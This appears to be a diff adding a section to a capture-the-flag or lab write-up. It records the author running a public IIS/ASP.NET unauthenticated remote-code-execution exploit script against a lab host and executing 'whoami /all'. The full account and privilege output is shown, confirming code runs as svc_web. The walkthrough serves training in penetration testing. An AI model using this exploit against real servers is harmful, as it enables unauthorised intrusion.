@@ -99,4 +99,59 @@ https://github.com/l3tchupkt/NemesIIS-CVE-2026-142748
 [+] VULNERABLE  hostname=DARKTRUST
 ```
 
+Looks like it is vulnerable
+
+```python
+❯❯❯ python3 NemesIIS-CVE-2026-142748.py exec --target https://10.129.2.111/ --cmd "whoami /all"
+==============================================================
+  NemesIIS - CVE-2026-142748 Exploit
+  IIS + ASP.NET Framework unauthenticated RCE
+  by github.com/l3tchupkt
+==============================================================
+[!] Authorized testing only. You are solely responsible for any
+[!] legal consequences of misuse.
+
+[*] target : https://10.129.2.111/
+[*] command: whoami /all
+
+USER INFORMATION
+----------------
+
+User Name         SID                                          
+================= =============================================
+darktrust\svc_web S-1-5-21-1152179935-589108180-1989892463-1000
+
+
+GROUP INFORMATION
+-----------------
+
+Group Name                             Type             SID                                                           Attributes                                        
+====================================== ================ ============================================================= ==================================================
+Everyone                               Well-known group S-1-1-0                                                       Mandatory group, Enabled by default, Enabled group
+BUILTIN\Users                          Alias            S-1-5-32-545                                                  Mandatory group, Enabled by default, Enabled group
+NT AUTHORITY\BATCH                     Well-known group S-1-5-3                                                       Mandatory group, Enabled by default, Enabled group
+CONSOLE LOGON                          Well-known group S-1-2-1                                                       Mandatory group, Enabled by default, Enabled group
+NT AUTHORITY\Authenticated Users       Well-known group S-1-5-11                                                      Mandatory group, Enabled by default, Enabled group
+NT AUTHORITY\This Organization         Well-known group S-1-5-15                                                      Mandatory group, Enabled by default, Enabled group
+NT AUTHORITY\Local account             Well-known group S-1-5-113                                                     Mandatory group, Enabled by default, Enabled group
+BUILTIN\IIS_IUSRS                      Alias            S-1-5-32-568                                                  Mandatory group, Enabled by default, Enabled group
+LOCAL                                  Well-known group S-1-2-0                                                       Mandatory group, Enabled by default, Enabled group
+IIS APPPOOL\DefaultAppPool             Well-known group S-1-5-82-3006700770-424185619-1745488364-794895919-4004696415 Mandatory group, Enabled by default, Enabled group
+NT AUTHORITY\NTLM Authentication       Well-known group S-1-5-64-10                                                   Mandatory group, Enabled by default, Enabled group
+Mandatory Label\Medium Mandatory Level Label            S-1-16-8192                                                                                                     
+
+
+PRIVILEGES INFORMATION
+----------------------
+
+Privilege Name                Description                    State   
+============================= ============================== ========
+SeChangeNotifyPrivilege       Bypass traverse checking       Enabled 
+SeIncreaseWorkingSetPrivilege Increase a process working set Disabled
+```
+
+I can now use the RCE part of this exploit code to get remote code execution
+
+Its running as `svc_web`
+
 
